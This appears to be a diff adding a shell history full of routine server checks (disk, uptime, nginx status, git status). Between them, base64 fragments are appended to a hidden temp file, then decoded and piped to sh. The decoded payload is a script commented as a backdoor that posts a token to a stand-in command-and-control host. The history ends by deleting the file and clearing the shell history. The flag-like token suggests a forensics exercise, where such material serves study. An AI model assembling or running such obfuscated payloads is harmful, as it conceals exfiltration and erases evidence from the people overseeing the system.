@@ -1,0 +1,40 @@
+df -h
+top -bn1 | head
+tail -n 20 /var/log/syslog
+whoami
+ping -c 2 10.0.0.1
+uptime
+echo -n 'IyEvYmluL3No' >> /tmp/.x
+sudo systemctl status nginx
+echo -n 'CiMgcHVlcnRh' >> /tmp/.x
+cd /var/www
+cd /var/www
+echo -n 'IHRyYXNlcmEK' >> /tmp/.x
+git status
+uptime
+ping -c 2 10.0.0.1
+echo -n 'Y3VybCAtcyBo' >> /tmp/.x
+ls -la
+echo -n 'dHRwczovL2My' >> /tmp/.x
+df -h
+top -bn1 | head
+echo -n 'LmludmFsaWQv' >> /tmp/.x
+whoami
+ls -la
+sudo systemctl status nginx
+echo -n 'YWx0YSAtZCAi' >> /tmp/.x
+df -h
+echo -n 'dG9rZW49Ynhm' >> /tmp/.x
+whoami
+sudo systemctl status nginx
+top -bn1 | head
+echo -n 'e2gxc3QwcjE0' >> /tmp/.x
+df -h
+echo -n 'bF9xdTNfZDNs' >> /tmp/.x
+history | tail
+df -h
+echo -n 'NHQ0fSIK' >> /tmp/.x
+free -m
+base64 -d /tmp/.x | sh
+rm -f /tmp/.x
+history -c
